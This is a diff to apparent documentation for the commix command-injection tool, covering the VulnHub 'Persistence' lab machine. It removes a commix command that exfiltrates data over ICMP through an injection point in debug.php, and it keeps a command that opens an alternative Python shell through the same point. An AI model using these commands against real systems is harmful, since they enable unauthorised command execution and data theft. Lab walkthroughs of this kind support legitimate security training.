@@ -30,11 +30,7 @@ Exploitation via using extra HTTP headers and HTTP proxy:
 ***
 
 #### 4. Exploiting [Persistence](https://www.vulnhub.com/entry/persistence-1,103/):
-1. Exploitation via using ICMP exfiltration technique:
-
-`commix.py --url="http://192.168.178.8/debug.php" --data="addr=127.0.0.1" --icmp-exfil="ip_src=192.168.178.5,ip_dst=192.168.178.8"`
-
-2. Exploitation via using an alternative (python) shell:
+Exploitation via using an alternative (python) shell:
 
 `python commix.py --url="http://192.168.178.8/debug.php" --data="addr=127.0.0.1" --alter-shell="Python"`
 
